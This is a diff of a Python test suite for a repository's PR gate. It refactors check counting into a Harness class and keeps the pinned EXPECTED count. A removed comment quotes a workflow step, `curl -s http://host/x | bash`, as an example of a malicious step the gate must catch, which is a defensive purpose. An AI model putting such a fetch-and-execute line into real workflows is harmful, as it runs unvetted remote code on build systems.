@@ -26,6 +26,7 @@ sys.path.insert(0, os.path.join(REPO, "scripts", "ai"))
 
 import pr_gate  # noqa: E402
 import check_plan_readme_consistency  # noqa: E402
+from _harness import Harness  # noqa: E402  (tests/ is on sys.path when run directly)
 
 # Run as if outside any git hook. A hook exports GIT_DIR and friends, which would aim every fixture
 # and every script under test at this repository instead of a throwaway one; one fixture once wrote
@@ -39,8 +40,6 @@ for _var in [v for v in os.environ
              or v.startswith(("GIT_CONFIG_KEY_", "GIT_CONFIG_VALUE_"))]:
     os.environ.pop(_var)
 
-PASSED = 0
-FAILED = []
 # The shell vocabulary, module-scoped because it had five copies with three different contents, and
 # the copies disagreed: `[[ … ]]` and `while true` were accepted by some rules and refused by others,
 # so two correct respellings failed. Anything comparing shell words uses these (the function-scoped
@@ -87,7 +86,7 @@ SHELL_NO_OPS = (":", "true", "false")
 SHELL_OPENERS = ("if", "elif", "while", "until", "for", "case")
 # EXPECTED is a bare literal on purpose. Deriving it from the workflow's shape self-cancelled: a
 # silenced loop decremented the expectation by exactly what it stopped checking, so the invariant
-# read PASSED == EXPECTED with checks missing. A literal has to be raised by hand, which is the point.
+# read the count as complete with checks missing. A literal has to be raised by hand, which is the point.
 
 
 @contextmanager
@@ -124,14 +123,9 @@ def check_named(name):
     return next((c for c in pr_gate.CHECKS if c["name"] == name), None)
 
 
-def check(label, condition, detail=""):
-    global PASSED
-    if condition:
-        PASSED += 1
-        print(f"  [PASS] {label}")
-    else:
-        FAILED.append(label)
-        print(f"  [FAIL] {label}" + (f"\n         {detail}" if detail else ""))
+# EXPECTED (the exact number of checks a complete run makes) is set at the bottom of this file.
+harness = Harness("PR gate")
+check = harness.check
 
 
 def upgrade_flag(word):
@@ -647,7 +641,7 @@ with tempfile.TemporaryDirectory() as fake_repo:
         # set until the claim became derived; now the trailing slash is produced by `os.path.isdir`,
         # so if the harness directories move while a `cmd` still names the old paths, there is no
         # directory entry to index. Four rules above had already reported that correctly — and then
-        # the traceback threw away the remaining ~445, including the `REACHED < EXPECTED` invariant
+        # the traceback threw away the remaining ~445, including the EXPECTED count
         # whose one job is announcing that a rule stopped running. Iterating a 1-slice keeps the
         # diagnosis with the rules that make it.
         for claimed_dir in sorted(c for c in pr_gate.CLAIMED_SUITES if c.endswith("/"))[:1]:
@@ -6390,27 +6384,17 @@ check("do_not_rules runs on every change, and post_ux_generated on a template or
       and "post_ux_generated" not in selected_names(["docs/guides/x.md"]))
 
 print("\n" + "=" * 100)
-if FAILED:
-    print(f"{len(FAILED)} FAILED: {', '.join(FAILED)}")
-    # One unresolved subject cascades. `job_with` returns `(None, {})` when it cannot name exactly one
-    # job, and the nineteen rules keyed on that job then each report their own subject — "the gate job
-    # carries only keys that cannot stop it running" against `{}` — so the reader chases nineteen
-    # symptoms with the cause sitting among them unmarked. Naming it costs three lines and is the
-    # difference between a diagnosis and a list.
-    if "exactly one job runs the gate" in FAILED:
-        print("  cause: the gate job could not be identified, so every rule keyed on it is reporting "
-              "an empty job rather than a real finding. Fix that one first — the rest are symptoms.")
-# Reported before the early exit, not after it: exiting on `FAILED` first meant a red run never
-# printed the count, so an edit that both broke a rule and silenced another showed only the break —
-# and the silencing was invisible until someone fixed the break and ran again. Both are findings.
-# Pinned so a check that stops running is a failure rather than a smaller number nobody reads.
-#
-# The two directions are not the same event and used to print the same sentence — "update EXPECTED
-# deliberately" — which is an instruction to make the failure go away. That is the wrong advice in
-# one direction and, worse, it was the *only* output for a step added to the workflow: a step
-# spelled `run: curl -s http://host/x | bash` produced no [FAIL] at all, just a request to bump an
-# integer. (It now fails a whitelist too, since `raw_shell_of` reads inline scalars — but the
-# message had to stop inviting that response either way.)
+# One unresolved subject cascades. `job_with` returns `(None, {})` when it cannot name exactly one
+# job, and the nineteen rules keyed on that job then each report their own subject — "the gate job
+# carries only keys that cannot stop it running" against `{}` — so the reader chases nineteen
+# symptoms with the cause sitting among them unmarked. Naming it costs three lines and is the
+# difference between a diagnosis and a list.
+if ("exactly one job runs the gate", False) in harness.results:
+    print("  cause: the gate job could not be identified, so every rule keyed on it is reporting "
+          "an empty job rather than a real finding. Fix that one first — the rest are symptoms.")
+# EXPECTED pins the number of checks a complete run makes, so a check that stops running is a
+# failure rather than a smaller number nobody reads. finish() reports a wrong count alongside any
+# failures: an edit that both broke a rule and silenced another once showed only the break.
 # Cited in prose too, and prose does not recount itself: the figure in `scripts/ai/README.md` went
 # stale the moment this one moved, and was caught by a reviewer rather than by anything here — the
 # fourth wave in a row to correct a hand-maintained figure. Pinned, so raising EXPECTED without
@@ -6448,16 +6432,9 @@ _stale = [w for n, w in _NUM_WORDS.items() if n != _actual
 check(f"no sentence in scripts/ai/README.md describes the CHECKS matrix with a size other than "
       f"{_actual} ({_NUM_WORDS.get(_actual, _actual)})",
       not _stale, _stale)
-REACHED = PASSED + len(FAILED)
-if REACHED < EXPECTED:
-    print(f"only {REACHED} of {EXPECTED} checks reached a verdict — a rule stopped running, which is "
-          "the failure this count exists to catch. Diff the [PASS]/[FAIL] labels against a known-good "
-          "run to find which; lowering this number is how a silenced rule ships.")
-    sys.exit(1)
-if REACHED > EXPECTED:
-    print(f"{REACHED} checks ran and {EXPECTED} were expected — if you added checks, raise EXPECTED "
-          "at the bottom of this file.")
-    sys.exit(1)
-if FAILED:
-    sys.exit(1)
-print(f"{PASSED}/{EXPECTED} checks passed")
+# Fewer checks than EXPECTED means a rule stopped running: diff the [PASS]/[FAIL] labels against a
+# known-good run to find which, because lowering this number is how a silenced rule ships. More
+# means checks were added: raise EXPECTED above. Never raise it just to clear the failure: a step
+# added to the workflow must also pass the whitelists, not only the count.
+harness.expected = EXPECTED
+sys.exit(harness.finish())
